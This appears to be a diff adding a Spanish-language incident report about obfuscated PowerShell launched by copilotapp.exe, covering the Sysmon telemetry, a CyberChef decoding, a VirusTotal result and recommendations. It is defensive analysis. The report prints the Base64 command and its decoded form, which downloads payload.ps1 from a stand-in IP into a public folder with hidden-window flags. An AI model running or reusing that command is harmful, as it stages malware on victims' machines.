@@ -1,0 +1,41 @@
+## Reporte de Incidente: Ejecución de PowerShell Ofuscado desde Archivo Ejecutable
+
+- **Fecha:** 2026-12-10 19:17:21
+- **Equipo Afectado:** `PC-FINANZAS-04` (Usuario: `System`)
+- **Fuente de Telemetría:** Microsoft Sysmon (`Event ID 1 - Process Create`)
+- **Severidad:** Alta
+- **Veredicto:** Verdadero Positivo (Simulación de ejecución ofuscada / Revisión de binario en endpoint)
+- **Estado:** Contenido
+
+---
+
+## 1. Resumen Ejecutivo
+Se analizó un escenario de ejecución de `powershell.exe` con parámetros de ocultamiento (`-W Hidden`) y carga útil codificada en Base64 (`-enc`), junto con la revisión del ejecutable `copilotapp.exe` en el host. Tras desofuscar la cadena con CyberChef, se identificó un intento de descarga de un script secundario (`payload.ps1`) desde una dirección IP externa hacia una carpeta pública del sistema. Se revisó el equipo y no existe `C:\Users\Public\update.ps1`.
+
+## 2. Análisis de Telemetría (Sysmon Event ID 1)
+La relación padre-hijo evidencia un comportamiento incompatible con el uso normal:
+
+| Campo Sysmon | Valor Observado | Hallazgo Analítico |
+| :--- | :--- | :--- |
+| **ParentImage** | `C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe` | Proceso padre anómalo |
+| **Image** | `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe` | Intérprete de comandos evaluado para ejecutar código oculto.|
+| **Flags usados** | `-NoP -NonI -W Hidden -enc` | Evita perfiles, desactiva modo interactivo y oculta la ventana al usuario. |
+
+## 3. Desofuscación con CyberChef
+
+### Cadena Base64 Original (`CommandLine`)
+```text
+SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAALQBVAHIAaQAgACIAaAB0AHQAcAA6AC8ALwAxADkAOAAuADUAMQAuADEAMAAwAC4ANAAyAC8AcABhAHkAbABvAGEAZAAuAHAAcwAxACIAIAAtAE8AdQB0AEYAaQBsAGUAIAAiAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAdQBwAGQAYQB0AGUALgBwAHMAMQAiAA==```
+
+En output de CyberChef con Base 64 y Decode text en UTF-16LE (1200):  Invoke-WebRequest -Uri "http://198.51.100.42/payload.ps1" -OutFile "C:\Users\Public\update.ps1"
+Se revisó y no existe C:\Users\Public\update.ps1 en el sistema.
+
+
+## 4. Resultado de HASH en VirusTotal
+Al consultar el HASH de copilotapp.exe 01cf1200c75623a7809367cf1d5c23c5c9907a81111b0540c9197bb7afb146f2 en VirusTotal, el resultado fue **1/67 detecciones** al momento de la consulta con coincidencia de Troyano.
+
+
+## 5. Recomendaciones
+- Validar firma digital y ruta de copilotapp.exe en el sistema y revisar si tiene procesos hijos anómalos.
+
+- Bloquear la IP / URL (hxxp://198.51.100.42/payload.ps1) si corresponde a un incidente activo
